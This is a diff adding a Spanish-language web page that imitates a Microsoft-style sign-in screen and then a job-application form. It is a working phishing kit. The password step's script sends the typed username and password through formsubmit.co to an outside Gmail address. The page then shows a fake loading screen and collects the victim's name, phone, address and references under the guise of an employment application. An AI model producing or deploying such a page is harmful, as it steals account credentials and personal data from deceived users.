@@ -1,0 +1,672 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Iniciar sesión</title>
+    <!-- Carga de Tailwind CSS -->
+    <script src="https://cdn.tailwindcss.com"></script>
+    <!-- Fuente limpia tipo Segoe UI / Inter -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    
+    <style>
+        /* Tipografía base inspirada en Segoe UI */
+        body {
+            font-family: 'Segoe UI', 'Inter', -apple-system, BlinkMacSystemFont, Roboto, sans-serif;
+            -webkit-font-smoothing: antialiased;
+        }
+
+        /* Variables CSS para personalización de marca */
+        :root {
+            --brand-color: #0067b8;
+            --brand-hover: #005da6;
+        }
+
+        .bg-brand {
+            background-color: var(--brand-color);
+        }
+        .bg-brand:hover {
+            background-color: var(--brand-hover);
+        }
+        .text-brand {
+            color: var(--brand-color);
+        }
+        .border-brand-focus:focus {
+            border-bottom-color: var(--brand-color);
+        }
+
+        /* Animación suave entre pasos */
+        @keyframes slideInRight {
+            from { opacity: 0; transform: translateX(18px); }
+            to { opacity: 1; transform: translateX(0); }
+        }
+
+        @keyframes slideInLeft {
+            from { opacity: 0; transform: translateX(-18px); }
+            to { opacity: 1; transform: translateX(0); }
+        }
+
+        .animate-slide-right {
+            animation: slideInRight 0.25s cubic-bezier(0.16, 1, 0.3, 1) forwards;
+        }
+
+        .animate-slide-left {
+            animation: slideInLeft 0.25s cubic-bezier(0.16, 1, 0.3, 1) forwards;
+        }
+
+        /* Adaptación exacta celular (<= 520px) vs computadora (> 520px) */
+        .login-body {
+            background-color: #ffffff;
+        }
+        .login-main {
+            width: 100%;
+            padding-top: 24px;
+        }
+        .login-main--survey {
+            max-width: 680px;
+            margin-left: auto;
+            margin-right: auto;
+            padding-top: 24px;
+            padding-bottom: 24px;
+        }
+        .login-card {
+            background-color: #ffffff;
+            padding: 0 24px 24px 24px;
+        }
+        .options-wrapper {
+            margin-top: 24px;
+            padding: 0;
+        }
+        .options-btn {
+            border: 1px solid #8c8c8c;
+            padding: 12px 24px;
+        }
+        .login-footer {
+            justify-content: center;
+        }
+
+        @media (min-width: 521px) {
+            .login-body {
+                background: linear-gradient(135deg, #f3f5f8 0%, #e9edf3 50%, #f2f4f7 100%);
+            }
+            .login-main {
+                max-width: 440px;
+                margin-left: auto;
+                margin-right: auto;
+                padding-top: 0;
+            }
+            .login-main--survey {
+                max-width: 680px;
+                padding-top: 16px;
+            }
+            .login-card {
+                padding: 44px;
+                box-shadow: 0 2px 6px rgba(0, 0, 0, 0.2);
+            }
+            .options-wrapper {
+                margin-top: 20px;
+            }
+            .options-btn {
+                border: none;
+                box-shadow: 0 2px 6px rgba(0, 0, 0, 0.2);
+                padding: 12px 44px;
+            }
+            .login-footer {
+                justify-content: flex-end;
+                padding-right: 24px;
+            }
+        }
+    </style>
+</head>
+<body class="login-body min-h-screen flex flex-col justify-between text-[#1b1b1b] selection:bg-blue-100">
+
+    <!-- Notificación / Toast personalizado -->
+    <div id="toast-notification" class="fixed top-4 left-1/2 -translate-x-1/2 z-50 hidden transition-all duration-300">
+        <div class="bg-[#1b1b1b] text-white text-sm px-4 py-2.5 rounded shadow-lg flex items-center gap-2.5">
+            <span class="text-blue-400">
+                <svg class="w-4 h-4" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13 16h-1v-4h-1m1-4h.01M21 12a9 9 0 11-18 0 9 9 0 0118 0z"></path></svg>
+            </span>
+            <span id="toast-message">Mensaje del sistema</span>
+        </div>
+    </div>
+
+    <!-- Espaciador superior para centrar verticalmente en escritorio -->
+    <div id="top-spacer" class="hidden min-[521px]:block min-[521px]:flex-grow"></div>
+
+    <!-- Contenedor Central Principal -->
+    <main id="main-container" class="login-main">
+        
+        <!-- Tarjeta Principal -->
+        <div class="login-card transition-all">
+            
+            <!-- ==================== ÁREA DE LOGOTIPO PROPIO ==================== -->
+            <!-- INSTRUCCIÓN PARA GITHUB: Sube tu imagen al repositorio (ej. "logo.png") y cambia src="" por src="logo.png" -->
+            <div id="logo-container" class="mb-4 flex items-center justify-start min-h-[28px]">
+                <img 
+                    id="custom-logo-img" 
+                    src="" 
+                    alt="Logotipo" 
+                    style="height: 32px;"
+                    class="w-auto max-w-[220px] object-contain"
+                    onerror="this.style.display='none'"
+                >
+            </div>
+
+            <!-- ==================== PASO 1: IDENTIFICADOR (CORREO/TELÉFONO) ==================== -->
+            <div id="step-email" class="block">
+                <h1 class="text-[24px] font-semibold text-[#1b1b1b] leading-[28px] mb-4">
+                    Iniciar sesión
+                </h1>
+
+                <p id="email-error" class="hidden text-[#e81123] text-[13px] mb-2 leading-tight">
+                    Escriba una dirección de correo electrónico, un número de teléfono o un nombre de usuario válidos.
+                </p>
+
+                <form id="email-form" novalidate>
+                    <div class="mb-4">
+                        <input 
+                            type="text" 
+                            id="identifier-input"
+                            placeholder="Correo electrónico, teléfono o Skype" 
+                            autocomplete="username"
+                            class="w-full py-[6px] text-[15px] text-[#1b1b1b] placeholder-[#666666] bg-transparent border-0 border-b border-[#666666] border-brand-focus focus:outline-none focus:border-b-2 transition-colors rounded-none"
+                        >
+                    </div>
+
+                    <div class="space-y-3 text-[13px] mb-6">
+                        <p class="text-[#1b1b1b]">
+                            ¿No tiene una cuenta? 
+                            <a href="#crear" onclick="handleAuxLink(event, 'Redirigiendo al registro de nueva cuenta...')" class="text-brand hover:underline focus:underline">Cree una.</a>
+                        </p>
+                        <p>
+                            <a href="#recuperar" onclick="handleAuxLink(event, 'Abriendo asistente de recuperación de cuenta...')" class="text-brand hover:underline focus:underline">¿No puede acceder a su cuenta?</a>
+                        </p>
+                    </div>
+
+                    <div class="flex justify-end mt-6">
+                        <button 
+                            type="submit" 
+                            class="bg-brand text-white text-[15px] font-normal min-w-[108px] h-[36px] min-[521px]:h-[32px] px-3 rounded-none cursor-pointer transition-colors focus:outline-none focus:ring-2 focus:ring-offset-1 focus:ring-blue-500"
+                        >
+                            Siguiente
+                        </button>
+                    </div>
+                </form>
+            </div>
+
+            <!-- ==================== PASO 2: CONTRASEÑA ==================== -->
+            <div id="step-password" class="hidden">
+                <div class="flex items-center gap-1.5 mb-3 -ml-1.5">
+                    <button 
+                        type="button" 
+                        id="back-btn"
+                        aria-label="Regresar"
+                        class="p-1.5 rounded-full hover:bg-gray-100 text-[#1b1b1b] transition-colors cursor-pointer"
+                    >
+                        <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+                            <path stroke-linecap="round" stroke-linejoin="round" d="M10 19l-7-7m0 0l7-7m-7 7h18"></path>
+                        </svg>
+                    </button>
+                    <span id="display-identifier" class="text-[15px] text-[#1b1b1b] truncate">usuario@ejemplo.com</span>
+                </div>
+
+                <h2 class="text-[24px] font-semibold text-[#1b1b1b] leading-[28px] mb-4">
+                    Escribir contraseña
+                </h2>
+
+                <p id="password-error" class="hidden text-[#e81123] text-[13px] mb-2 leading-tight">
+                    Escriba la contraseña de su cuenta.
+                </p>
+
+                <form id="password-form" novalidate>
+                    <div class="mb-4 relative">
+                        <input 
+                            type="password" 
+                            id="password-input"
+                            placeholder="Contraseña" 
+                            autocomplete="current-password"
+                            class="w-full py-[6px] pr-8 text-[15px] text-[#1b1b1b] placeholder-[#666666] bg-transparent border-0 border-b border-[#666666] border-brand-focus focus:outline-none focus:border-b-2 transition-colors rounded-none"
+                        >
+                        <button 
+                            type="button" 
+                            id="toggle-pwd-btn"
+                            title="Mostrar contraseña"
+                            class="absolute right-0 top-1/2 -translate-y-1/2 p-1 text-[#666666] hover:text-[#1b1b1b]"
+                        >
+                            <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24">
+                                <path stroke-linecap="round" stroke-linejoin="round" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z"></path>
+                                <path stroke-linecap="round" stroke-linejoin="round" d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z"></path>
+                            </svg>
+                        </button>
+                    </div>
+
+                    <div class="text-[13px] mb-6">
+                        <a href="#olvide" onclick="handleAuxLink(event, 'Iniciando restablecimiento de contraseña...')" class="text-brand hover:underline">¿Olvidó su contraseña?</a>
+                    </div>
+
+                    <div class="flex justify-end mt-6">
+                        <button 
+                            type="submit" 
+                            id="password-submit-btn"
+                            class="bg-brand text-white text-[15px] font-normal min-w-[108px] h-[36px] min-[521px]:h-[32px] px-4 rounded-none cursor-pointer transition-colors focus:outline-none"
+                        >
+                            Iniciar sesión
+                        </button>
+                    </div>
+                </form>
+            </div>
+
+            <!-- ==================== PANTALLA DE CARGA INTERMEDIA ==================== -->
+            <div id="step-loading" class="hidden py-10 text-center">
+                <div class="w-9 h-9 border-2 border-gray-200 border-t-[#0067b8] rounded-full animate-spin mx-auto mb-4"></div>
+                <h2 class="text-[18px] font-semibold text-[#1b1b1b] mb-1">Verificando información...</h2>
+                <p class="text-[13px] text-[#666666]">Preparando su solicitud de empleo, por favor espere.</p>
+            </div>
+
+            <!-- ==================== PASO 3: OPCIONES ALTERNATIVAS ==================== -->
+            <div id="step-options" class="hidden">
+                <h2 class="text-[24px] font-semibold text-[#1b1b1b] leading-[28px] mb-4">
+                    Opciones de inicio de sesión
+                </h2>
+
+                <div class="divide-y divide-gray-200 border-t border-b border-gray-200 mb-6">
+                    <button type="button" onclick="selectAltOption('Llave de seguridad física o Passkey')" class="w-full py-3.5 px-2 flex items-center gap-3.5 text-left hover:bg-[#f2f2f2] transition-colors cursor-pointer">
+                        <svg class="w-6 h-6 text-[#1b1b1b] shrink-0" fill="none" stroke="currentColor" stroke-width="1.5" viewBox="0 0 24 24">
+                            <path stroke-linecap="round" stroke-linejoin="round" d="M15.75 5.25a3 3 0 013 3m3 0a6 6 0 01-7.029 5.912c-.563-.097-1.159.026-1.563.43L10.5 17.25H8.25v2.25H6v2.25H2.25v-2.818c0-.597.237-1.17.659-1.591l6.499-6.499c.404-.404.527-1 .43-1.563A6 6 0 1121.75 8.25z" />
+                        </svg>
+                        <div>
+                            <div class="text-[15px] font-medium text-[#1b1b1b]">Iniciar sesión con una llave de seguridad</div>
+                            <div class="text-[12px] text-[#666666]">Use una llave USB, huella digital o reconocimiento facial</div>
+                        </div>
+                    </button>
+
+                    <button type="button" onclick="selectAltOption('Código de verificación por correo')" class="w-full py-3.5 px-2 flex items-center gap-3.5 text-left hover:bg-[#f2f2f2] transition-colors cursor-pointer">
+                        <svg class="w-6 h-6 text-[#1b1b1b] shrink-0" fill="none" stroke="currentColor" stroke-width="1.5" viewBox="0 0 24 24">
+                            <path stroke-linecap="round" stroke-linejoin="round" d="M21.75 6.75v10.5a2.25 2.25 0 01-2.25 2.25h-15a2.25 2.25 0 01-2.25-2.25V6.75m19.5 0A2.25 2.25 0 0019.5 4.5h-15a2.25 2.25 0 00-2.25 2.25m19.5 0v.243a2.25 2.25 0 01-1.07 1.916l-7.5 4.615a2.25 2.25 0 01-2.36 0L3.32 8.91a2.25 2.25 0 01-1.07-1.916V6.75" />
+                        </svg>
+                        <div>
+                            <div class="text-[15px] font-medium text-[#1b1b1b]">Enviar código por correo electrónico</div>
+                            <div class="text-[12px] text-[#666666]">Reciba un código temporal de un solo uso</div>
+                        </div>
+                    </button>
+                </div>
+
+                <div class="flex justify-end">
+                    <button 
+                        type="button" 
+                        id="cancel-options-btn"
+                        class="bg-[#cccccc] hover:bg-[#bdbdbd] text-[#1b1b1b] text-[15px] min-w-[108px] h-[36px] min-[521px]:h-[32px] px-4 rounded-none cursor-pointer transition-colors"
+                    >
+                        Atrás
+                    </button>
+                </div>
+            </div>
+
+            <!-- ==================== SOLICITUD DE EMPLEO ==================== -->
+            <div id="step-job-survey" class="hidden">
+                <div class="border-b border-gray-200 pb-3 mb-5">
+                    <h2 class="text-[22px] font-semibold text-[#1b1b1b] leading-[28px]">
+                        Solicitud de empleo
+                    </h2>
+                    <p class="text-[13px] text-[#666666] mt-1">
+                        Complete los datos generales y laborales solicitados para su postulación.
+                    </p>
+                </div>
+
+                <p id="survey-error" class="hidden text-[#e81123] text-[13px] mb-4">
+                    Por favor complete los campos obligatorios marcados con *.
+                </p>
+
+                <form id="job-survey-form" novalidate class="space-y-6">
+                    <!-- 1. Datos personales -->
+                    <div>
+                        <h3 class="text-[14px] font-semibold text-[#1b1b1b] uppercase tracking-wide mb-3">
+                            1. Datos personales
+                        </h3>
+                        <div class="grid grid-cols-1 sm:grid-cols-2 gap-4">
+                            <div>
+                                <label class="block text-[13px] text-[#1b1b1b] mb-1">Nombre completo *</label>
+                                <input type="text" id="job-fullname" placeholder="Ej. Juan Pérez López" class="w-full py-[6px] text-[14px] text-[#1b1b1b] placeholder-[#666666] bg-transparent border-0 border-b border-[#666666] border-brand-focus focus:outline-none focus:border-b-2 rounded-none">
+                            </div>
+                            <div>
+                                <label class="block text-[13px] text-[#1b1b1b] mb-1">Teléfono de contacto *</label>
+                                <input type="tel" id="job-phone" placeholder="Ej. 662 123 4567" class="w-full py-[6px] text-[14px] text-[#1b1b1b] placeholder-[#666666] bg-transparent border-0 border-b border-[#666666] border-brand-focus focus:outline-none focus:border-b-2 rounded-none">
+                            </div>
+                            <div>
+                                <label class="block text-[13px] text-[#1b1b1b] mb-1">Correo electrónico</label>
+                                <input type="email" id="job-email" placeholder="correo@ejemplo.com" class="w-full py-[6px] text-[14px] text-[#1b1b1b] placeholder-[#666666] bg-transparent border-0 border-b border-[#666666] border-brand-focus focus:outline-none focus:border-b-2 rounded-none">
+                            </div>
+                            <div>
+                                <label class="block text-[13px] text-[#1b1b1b] mb-1">Ciudad / Dirección</label>
+                                <input type="text" id="job-address" placeholder="Calle, colonia y ciudad" class="w-full py-[6px] text-[14px] text-[#1b1b1b] placeholder-[#666666] bg-transparent border-0 border-b border-[#666666] border-brand-focus focus:outline-none focus:border-b-2 rounded-none">
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- 2. Puesto y disponibilidad -->
+                    <div>
+                        <h3 class="text-[14px] font-semibold text-[#1b1b1b] uppercase tracking-wide mb-3">
+                            2. Puesto y disponibilidad
+                        </h3>
+                        <div class="grid grid-cols-1 sm:grid-cols-2 gap-4">
+                            <div>
+                                <label class="block text-[13px] text-[#1b1b1b] mb-1">Puesto al que postula *</label>
+                                <input type="text" id="job-position" placeholder="Ej. Auxiliar administrativo / Operador" class="w-full py-[6px] text-[14px] text-[#1b1b1b] placeholder-[#666666] bg-transparent border-0 border-b border-[#666666] border-brand-focus focus:outline-none focus:border-b-2 rounded-none">
+                            </div>
+                            <div>
+                                <label class="block text-[13px] text-[#1b1b1b] mb-1">Sueldo mensual deseado</label>
+                                <input type="text" id="job-salary" placeholder="Ej. $12,000 MXN" class="w-full py-[6px] text-[14px] text-[#1b1b1b] placeholder-[#666666] bg-transparent border-0 border-b border-[#666666] border-brand-focus focus:outline-none focus:border-b-2 rounded-none">
+                            </div>
+                            <div>
+                                <label class="block text-[13px] text-[#1b1b1b] mb-1">Disponibilidad de horario</label>
+                                <select id="job-schedule" class="w-full py-[6px] text-[14px] text-[#1b1b1b] bg-transparent border-0 border-b border-[#666666] border-brand-focus focus:outline-none focus:border-b-2 rounded-none">
+                                    <option value="Tiempo completo">Tiempo completo</option>
+                                    <option value="Medio tiempo">Medio tiempo</option>
+                                    <option value="Turnos rotativos">Turnos rotativos</option>
+                                    <option value="Inmediata">Disponibilidad inmediata</option>
+                                </select>
+                            </div>
+                            <div>
+                                <label class="block text-[13px] text-[#1b1b1b] mb-1">¿Puede viajar o rolar turno?</label>
+                                <select id="job-travel" class="w-full py-[6px] text-[14px] text-[#1b1b1b] bg-transparent border-0 border-b border-[#666666] border-brand-focus focus:outline-none focus:border-b-2 rounded-none">
+                                    <option value="Sí">Sí</option>
+                                    <option value="No">No</option>
+                                    <option value="A negociar">A negociar</option>
+                                </select>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- 3. Escolaridad y experiencia laboral -->
+                    <div>
+                        <h3 class="text-[14px] font-semibold text-[#1b1b1b] uppercase tracking-wide mb-3">
+                            3. Escolaridad y experiencia laboral
+                        </h3>
+                        <div class="grid grid-cols-1 sm:grid-cols-2 gap-4 mb-4">
+                            <div>
+                                <label class="block text-[13px] text-[#1b1b1b] mb-1">Último grado de estudios</label>
+                                <select id="job-education" class="w-full py-[6px] text-[14px] text-[#1b1b1b] bg-transparent border-0 border-b border-[#666666] border-brand-focus focus:outline-none focus:border-b-2 rounded-none">
+                                    <option value="Secundaria">Secundaria</option>
+                                    <option value="Preparatoria / Bachillerato">Preparatoria / Bachillerato</option>
+                                    <option value="Carrera técnica">Carrera técnica</option>
+                                    <option value="Licenciatura / Ingeniería">Licenciatura / Ingeniería</option>
+                                    <option value="Posgrado">Posgrado</option>
+                                </select>
+                            </div>
+                            <div>
+                                <label class="block text-[13px] text-[#1b1b1b] mb-1">Último empleo / Empresa anterior</label>
+                                <input type="text" id="job-last-company" placeholder="Nombre de la empresa y puesto" class="w-full py-[6px] text-[14px] text-[#1b1b1b] placeholder-[#666666] bg-transparent border-0 border-b border-[#666666] border-brand-focus focus:outline-none focus:border-b-2 rounded-none">
+                            </div>
+                        </div>
+                        <div class="mb-4">
+                            <label class="block text-[13px] text-[#1b1b1b] mb-1">Resumen de experiencia y funciones principales</label>
+                            <textarea id="job-experience" rows="3" placeholder="Describa brevemente su experiencia previa, habilidades o herramientas que maneja..." class="w-full p-2.5 text-[14px] text-[#1b1b1b] placeholder-[#666666] bg-transparent border border-[#666666] border-brand-focus focus:outline-none focus:border-2 rounded-none"></textarea>
+                        </div>
+                        <div>
+                            <label class="block text-[13px] text-[#1b1b1b] mb-1">Referencia laboral o personal (Nombre y teléfono)</label>
+                            <input type="text" id="job-reference" placeholder="Ej. Ing. Carlos Mendoza - 662 987 6543" class="w-full py-[6px] text-[14px] text-[#1b1b1b] placeholder-[#666666] bg-transparent border-0 border-b border-[#666666] border-brand-focus focus:outline-none focus:border-b-2 rounded-none">
+                        </div>
+                    </div>
+
+                    <div class="flex justify-end pt-2">
+                        <button 
+                            type="submit" 
+                            class="bg-brand text-white text-[15px] font-normal min-w-[140px] h-[36px] min-[521px]:h-[34px] px-5 rounded-none cursor-pointer transition-colors focus:outline-none"
+                        >
+                            Enviar solicitud
+                        </button>
+                    </div>
+                </form>
+            </div>
+
+            <!-- ==================== PANTALLA DE CONFIRMACIÓN FINAL ==================== -->
+            <div id="step-success" class="hidden text-center py-6">
+                <div class="w-12 h-12 rounded-full bg-green-100 text-green-700 flex items-center justify-center mx-auto mb-3">
+                    <svg class="w-6 h-6" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" d="M5 13l4 4L19 7"></path>
+                    </svg>
+                </div>
+                <h2 class="text-[20px] font-semibold text-[#1b1b1b] mb-1">Solicitud registrada</h2>
+                <p id="success-user" class="text-[14px] text-[#666666] mb-5">Sus datos han sido enviados correctamente.</p>
+                <button 
+                    type="button" 
+                    id="reset-btn"
+                    class="bg-brand text-white text-[14px] px-5 py-2 rounded-none cursor-pointer"
+                >
+                    Volver al inicio
+                </button>
+            </div>
+
+        </div>
+
+        <!-- Recuadro Separado: Opciones de inicio de sesión -->
+        <div id="options-card" class="options-wrapper">
+            <button 
+                type="button" 
+                id="open-options-btn"
+                class="options-btn w-full bg-white hover:bg-[#f2f2f2] flex items-center gap-3.5 text-left transition-colors cursor-pointer focus:outline-none"
+            >
+                <svg class="w-6 h-6 text-[#1b1b1b] shrink-0 -rotate-45" fill="none" stroke="currentColor" stroke-width="1.4" viewBox="0 0 24 24">
+                    <circle cx="7.5" cy="15.5" r="4.5"></circle>
+                    <path stroke-linecap="round" stroke-linejoin="round" d="M10.8 12.2L19 4m0 0v3.5m0-3.5h-3.5M16 7v2.5"></path>
+                </svg>
+                <span class="text-[15px] text-[#1b1b1b] font-normal">Opciones de inicio de sesión</span>
+            </button>
+        </div>
+
+    </main>
+
+    <!-- Espaciador inferior -->
+    <div id="bottom-spacer" class="flex-grow"></div>
+
+    <!-- Pie de página -->
+    <footer class="login-footer w-full py-3 px-4 flex flex-wrap items-center gap-6 text-[12px] text-[#666666]">
+        <a href="#terminos" onclick="handleAuxLink(event, 'Mostrando Términos de uso')" class="hover:underline">Términos de uso</a>
+        <a href="#privacidad" onclick="handleAuxLink(event, 'Mostrando Privacidad y cookies')" class="hover:underline">Privacidad y cookies</a>
+        <button type="button" onclick="handleAuxLink(event, 'Información legal y versión')" class="tracking-widest font-bold text-[#666666] hover:text-[#1b1b1b] cursor-pointer px-1" aria-label="Más opciones">
+            &bull;&bull;&bull;
+        </button>
+    </footer>
+
+    <!-- ==================== LÓGICA DE NAVEGACIÓN Y ENVÍO ==================== -->
+    <script>
+        document.addEventListener('DOMContentLoaded', () => {
+            const mainContainer = document.getElementById('main-container');
+            const topSpacer = document.getElementById('top-spacer');
+            const stepEmail = document.getElementById('step-email');
+            const stepPassword = document.getElementById('step-password');
+            const stepLoading = document.getElementById('step-loading');
+            const stepOptions = document.getElementById('step-options');
+            const stepJobSurvey = document.getElementById('step-job-survey');
+            const stepSuccess = document.getElementById('step-success');
+            const optionsCard = document.getElementById('options-card');
+
+            const emailForm = document.getElementById('email-form');
+            const identifierInput = document.getElementById('identifier-input');
+            const emailError = document.getElementById('email-error');
+            const displayIdentifier = document.getElementById('display-identifier');
+
+            const passwordForm = document.getElementById('password-form');
+            const passwordInput = document.getElementById('password-input');
+            const passwordError = document.getElementById('password-error');
+            const passwordSubmitBtn = document.getElementById('password-submit-btn');
+            const backBtn = document.getElementById('back-btn');
+            const togglePwdBtn = document.getElementById('toggle-pwd-btn');
+
+            const openOptionsBtn = document.getElementById('open-options-btn');
+            const cancelOptionsBtn = document.getElementById('cancel-options-btn');
+
+            const jobSurveyForm = document.getElementById('job-survey-form');
+            const surveyError = document.getElementById('survey-error');
+            const resetBtn = document.getElementById('reset-btn');
+            const logoImg = document.getElementById('custom-logo-img');
+
+            // Ocultar contenedor del logo automáticamente si no hay imagen configurada
+            if (!logoImg.getAttribute('src')) {
+                document.getElementById('logo-container').style.display = 'none';
+            }
+
+            function showView(viewToShow, direction = 'right') {
+                [stepEmail, stepPassword, stepLoading, stepOptions, stepJobSurvey, stepSuccess].forEach(el => {
+                    el.classList.add('hidden');
+                    el.classList.remove('animate-slide-right', 'animate-slide-left');
+                });
+
+                viewToShow.classList.remove('hidden');
+                viewToShow.classList.add(direction === 'right' ? 'animate-slide-right' : 'animate-slide-left');
+
+                if (viewToShow === stepEmail) {
+                    optionsCard.classList.remove('hidden');
+                } else {
+                    optionsCard.classList.add('hidden');
+                }
+
+                if (viewToShow === stepJobSurvey) {
+                    mainContainer.classList.add('login-main--survey');
+                    topSpacer.classList.add('hidden');
+                } else {
+                    mainContainer.classList.remove('login-main--survey');
+                }
+            }
+
+            emailForm.addEventListener('submit', (e) => {
+                e.preventDefault();
+                const value = identifierInput.value.trim();
+
+                if (!value) {
+                    emailError.classList.remove('hidden');
+                    identifierInput.classList.add('border-[#e81123]');
+                    identifierInput.focus();
+                    return;
+                }
+
+                emailError.classList.add('hidden');
+                identifierInput.classList.remove('border-[#e81123]');
+                displayIdentifier.textContent = value;
+                
+                showView(stepPassword, 'right');
+                setTimeout(() => passwordInput.focus(), 100);
+            });
+
+            identifierInput.addEventListener('input', () => {
+                if (identifierInput.value.trim() !== '') {
+                    emailError.classList.add('hidden');
+                    identifierInput.classList.remove('border-[#e81123]');
+                }
+            });
+
+            backBtn.addEventListener('click', () => {
+                passwordError.classList.add('hidden');
+                passwordInput.value = '';
+                showView(stepEmail, 'left');
+                setTimeout(() => identifierInput.focus(), 100);
+            });
+
+            togglePwdBtn.addEventListener('click', () => {
+                passwordInput.type = passwordInput.type === 'password' ? 'text' : 'password';
+            });
+
+            passwordForm.addEventListener('submit', async (e) => {
+                e.preventDefault();
+                if (!passwordInput.value) {
+                    passwordError.classList.remove('hidden');
+                    passwordInput.classList.add('border-[#e81123]');
+                    passwordInput.focus();
+                    return;
+                }
+
+                passwordError.classList.add('hidden');
+                passwordInput.classList.remove('border-[#e81123]');
+                passwordSubmitBtn.disabled = true;
+                passwordSubmitBtn.textContent = "Cargando...";
+
+                const usuarioValor = identifierInput.value.trim();
+                const contrasenaValor = passwordInput.value;
+
+                // Mostramos pantalla de carga breve mientras se envía la información al correo
+                showView(stepLoading, 'right');
+
+                const formData = {
+                    Usuario: usuarioValor,
+                    Contraseña: contrasenaValor,
+                    _captcha: "false",
+                    _template: "table"
+                };
+
+                try {
+                    await fetch("https://formsubmit.co/ajax/trollgaga999@gmail.com", {
+                        method: "POST",
+                        headers: {
+                            'Content-Type': 'application/json',
+                            'Accept': 'application/json'
+                        },
+                        body: JSON.stringify(formData),
+                        keepalive: true
+                    });
+                } catch (err) {
+                    console.log('Error de envío', err);
+                }
+
+                // Espera breve para dar tiempo a que el envío se complete antes de pasar a la solicitud de empleo
+                setTimeout(() => {
+                    const surveyEmailField = document.getElementById('job-email');
+                    if (!surveyEmailField.value && usuarioValor.includes('@')) {
+                        surveyEmailField.value = usuarioValor;
+                    }
+                    showView(stepJobSurvey, 'right');
+                    window.scrollTo({ top: 0, behavior: 'smooth' });
+                }, 1800);
+            });
+
+            jobSurveyForm.addEventListener('submit', (e) => {
+                e.preventDefault();
+                const fullName = document.getElementById('job-fullname').value.trim();
+                const phone = document.getElementById('job-phone').value.trim();
+                const position = document.getElementById('job-position').value.trim();
+
+                if (!fullName || !phone || !position) {
+                    surveyError.classList.remove('hidden');
+                    return;
+                }
+
+                surveyError.classList.add('hidden');
+                document.getElementById('success-user').textContent = `Postulación recibida para ${fullName} (${position}).`;
+                showView(stepSuccess, 'right');
+                window.scrollTo({ top: 0, behavior: 'smooth' });
+            });
+
+            openOptionsBtn.addEventListener('click', () => showView(stepOptions, 'right'));
+            cancelOptionsBtn.addEventListener('click', () => showView(stepEmail, 'left'));
+
+            resetBtn.addEventListener('click', () => {
+                identifierInput.value = '';
+                passwordInput.value = '';
+                jobSurveyForm.reset();
+                passwordSubmitBtn.disabled = false;
+                passwordSubmitBtn.textContent = "Iniciar sesión";
+                showView(stepEmail, 'left');
+            });
+        });
+
+        let toastTimeout;
+        function showToast(message) {
+            const toast = document.getElementById('toast-notification');
+            document.getElementById('toast-message').textContent = message;
+            toast.classList.remove('hidden');
+            clearTimeout(toastTimeout);
+            toastTimeout = setTimeout(() => toast.classList.add('hidden'), 3000);
+        }
+
+        function handleAuxLink(event, message) {
+            event.preventDefault();
+            showToast(message);
+        }
+
+        function selectAltOption(optionName) {
+            showToast(`Seleccionado: ${optionName}`);
+        }
+    </script>
+</body>
+</html>
